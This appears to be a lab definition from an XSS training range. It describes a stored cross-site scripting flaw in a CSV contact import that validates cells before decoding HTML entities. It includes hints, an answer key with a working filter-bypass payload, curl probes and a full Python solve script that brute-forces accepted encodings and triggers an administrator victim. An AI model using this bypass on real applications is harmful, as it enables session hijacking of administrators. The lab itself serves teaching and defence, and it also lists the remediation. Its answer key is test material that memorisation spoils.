@@ -1,0 +1,256 @@
+id: rest-contacts-import-entities
+order: 60
+title: A blind CSV import that decodes entities
+category: rest-api
+technique: filter-bypass
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: very-hard
+summary: Partner contacts are imported from the CRM's CSV export through the REST API; the import only reports counts.
+description: |
+  Partner contacts come from the CRM as a **CSV export**, imported through the REST API. Rows that look like markup
+  are skipped, and the import job only tells you **how many** rows were imported, never which ones or why. An
+  administrator reviews each import under **Administration → Imports**.
+
+  You only have a one-bit answer per row. Work out what the import accepts with a script.
+
+  Make script run when **Dana Whitfield** (administrator) opens the newest import.
+application:
+  feature: Contact imports (CRM CSV export) and their admin review
+  route: /admin/imports/[id]
+  method: POST /api/v2/imports/contacts (text/csv) → GET /admin/imports/:id (render)
+vulnerable_input:
+  source: text/csv request body of POST /api/v2/imports/contacts
+  name: any cell (name)
+output_context: HTML table cell (server-rendered import review)
+sink: admin/import.ejs — <td><%- c %></td> from cellHtml() in src/routes/imports-admin.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-174
+    name: Double Decoding of the Same Data
+  - id: CWE-179
+    name: 'Incorrect Behavior Order: Early Validation'
+learning_objectives:
+- Turn a count-only answer into an oracle and script the probing.
+- Recognise validation that runs before decoding.
+- Find the character references a pattern does not list.
+prerequisites:
+- Completed "Double decoding after validation in discussion highlights".
+- Your API key from the Developers page.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: An alert() dialog opens while Dana views an import at /admin/imports/<id>.
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/imports/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/imports
+  - clickAndWait: '#import-list a.import-link'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-contacts-import-entities). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-contacts-import-entities", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/api/rest-workspace.js
+  - services/app/src/routes/imports-admin.js
+  region: lab:rest-contacts-import-entities
+  vulnerable: Each cell is checked (tag start, handlers, javascript:, &lt; &#60; &#x3c;) and then HTML-entity-decoded; the review prints cells raw.
+  secure: Cells are decoded first and the decoded value is refused if it contains < or >; the review HTML-encodes every cell.
+  secure_reference: services/app/src/api/rest-workspace.js and services/app/src/routes/imports-admin.js (#region lab:rest-contacts-import-entities, secure branches)
+  data_flow:
+  - 'Source: POST /api/v2/imports/contacts, Content-Type text/csv'
+  - 'Filter: CELL_RULES on the raw cell — &#060; (leading zero) and onerror&#61; match none of them'
+  - 'Transform: decodeEntities() — &#060; → <, &#61; → ='
+  - 'Storage: contact_import_rows.name = <img src=x onerror=…>'
+  - 'Oracle: GET /api/v2/imports/:id answers counts only (imported / rejected)'
+  - 'Sink: GET /admin/imports/:id prints each cell raw'
+  root_cause: |
+    Validation ran before decoding, and listed some spellings of "<" instead of looking at the decoded value. The
+    review page then trusted the stored value instead of encoding it.
+  remediation: |
+    Decode once, validate the decoded value, and encode at output. Prefer storing imported values as text and
+    encoding everywhere they are shown.
+hints:
+- One row per import turns the "imported" count into a yes/no answer. Script it.
+- The API reference says the CRM writes names HTML-encoded and the import decodes them. Does it check before or after?
+- There is more than one way to write a numeric character reference for "<". And "=" can be a reference too.
+solution:
+  payload: '&#060;img src=x onerror&#61;alert(document.domain)>'
+  walkthrough: |
+    1. The `POST /imports/contacts` entry in `/api/v2/openapi.json` says the CRM writes names HTML-encoded and the
+       import decodes them. An import answers `202` with a job id; `GET /api/v2/imports/<id>` gives only
+       `rows`, `imported` and `rejected`.
+    2. Probe with one row per import, so `imported` (0 or 1) tells whether a cell passed:
+       ```
+       printf 'name,company,email,phone\n"&#060;img",Brightline Freight,ops@brightline.test,+353 1 555 0101\n' |
+         curl -X POST http://localhost:8280/api/v2/imports/contacts -H "Authorization: Bearer $KEY" \
+           -H "Content-Type: text/csv" --data-binary @-
+       curl http://localhost:8280/api/v2/imports/<id> -H "Authorization: Bearer $KEY"
+       ```
+       `<img`, `&lt;img`, `&#60;img` and `&#x3c;img` are rejected; `&#060;img` (a leading zero) is imported. For the
+       handler, `onerror=` and `onerror =` are rejected; `onerror&#61;` is imported.
+    3. Import the payload row last, so it is the newest import:
+       ```
+       name,company,email,phone
+       Aoife O&#39;Brien,Brightline Freight,aoife@brightline.test,+353 1 555 0101
+       "&#060;img src=x onerror&#61;alert(document.domain)>",Brightline Freight,ops@brightline.test,+353 1 555 0102
+       ```
+       The cell is decoded to `<img src=x onerror=alert(document.domain)>` after the check.
+    4. Run the victim simulation: Dana opens Administration → Imports and the newest import.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A blind CSV import that decodes entities: solution script.
+
+    The import answers only counts, so each candidate spelling is sent in its own one-row import and the
+    "imported" count (0 or 1) says whether the filter let it through."""
+    LAB = 'rest-contacts-import-entities'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+    HEADER = 'name,company,email,phone\r\n'
+
+
+    def import_rows(names):
+        csv = HEADER + ''.join(f'"{n}",Brightline Freight,ops@brightline.test,+353 1 555 0101\r\n' for n in names)
+        status, _, text, _ = alex.send('POST', '/api/v2/imports/contacts', csv, {'Content-Type': 'text/csv'})
+        job = json.loads(text)['data']['id']
+        return job, alex.get_json(f'/api/v2/imports/{job}')[2]['data']['imported']
+
+
+    def first_passing(label, candidates):
+        for c in candidates:
+            _, imported = import_rows([c])
+            print(f'   {label} {c!r:28} imported={imported}')
+            if imported:
+                return c
+        sys.exit(f'No spelling of {label} passes.')
+
+
+    step('Probe one row per import: which spelling of "<" and of "=" passes the filter?')
+    lt = first_passing('<', ['<img', '&lt;img', '&LT;img', '&#60;img', '&#x3c;img', '&#X3C;img', '&#060;img', '&#x003c;img'])
+    eq = first_passing('=', ['onerror=x', 'onerror =x', 'onerror&#61;x', 'onerror&equals;x'])
+    payload = f'{lt} src=x {eq[:-1]}alert(document.domain)>'
+
+    step('The import with the payload row (and a normal one), last so it is the newest import:')
+    job, imported = import_rows(['Aoife O&#39;Brien', payload])
+    print(f'   import #{job}: imported={imported}, row 2 = {payload}')
+
+    step('Dana reviews the newest import.')
+    sys.exit(0 if run_victim() else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /api/v2/imports/contacts
+  - fill:
+      selector: '#console-headers'
+      value: 'Content-Type: text/csv'
+  - fill:
+      selector: '#console-body'
+      value: |
+        name,company,email,phone
+        Aoife O&#39;Brien,Brightline Freight,aoife@brightline.test,+353 1 555 0101
+        "&#060;img src=x onerror&#61;alert(document.domain)>",Brightline Freight,ops@brightline.test,+353 1 555 0102
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
